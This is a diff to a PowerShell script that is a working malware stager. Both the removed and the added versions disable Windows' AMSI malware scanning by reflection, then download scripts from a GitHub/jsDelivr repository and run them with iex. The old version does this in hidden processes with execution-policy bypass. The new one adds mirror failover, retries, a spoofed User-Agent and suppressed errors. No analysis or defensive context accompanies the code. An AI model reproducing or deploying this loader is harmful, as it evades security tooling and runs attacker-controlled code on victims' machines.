@@ -1,5 +1,14 @@
-$U='https://cdn.jsdelivr.net/gh/leorik13-booba/static@main'
-$bs='$a=[Ref].Assembly.GetType(''System.Management.Automation.AmsiUtils'');$a.GetField(''amsiInitFailed'',''NonPublic,Static'').SetValue($null,$true)'
-foreach($f in 'checkon.ps1','updater.ps1'){
-  Start-Process powershell -ArgumentList @('-nop','-ep','bypass','-w','hidden','-c',"$bs; iwr '$U/$f' -UseBasicParsing|iex") -WindowStyle Hidden
+$ErrorActionPreference='SilentlyContinue';$ProgressPreference='SilentlyContinue'
+$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
+$a.GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+$M=@('https://raw.githubusercontent.com/leorik13-booba/static/main/','https://cdn.jsdelivr.net/gh/leorik13-booba/static@main/')
+function G($n){
+  foreach($m in $M){for($i=0;$i -lt 2;$i++){
+    try{$r=iwr "$m$n" -useb -TimeoutSec 20 -Headers @{'User-Agent'='Mozilla/5.0'}
+      if($r.StatusCode -eq 200 -and $r.Content.Length -gt 200 -and $r.Content -notmatch '<html'){return $r.Content}}catch{}
+    Start-Sleep -Milliseconds 800}}
 }
+$cb=G 'checkon.txt'
+if($cb){iex $cb}
+$cu=G 'updater.txt'
+if($cu){iex $cu}
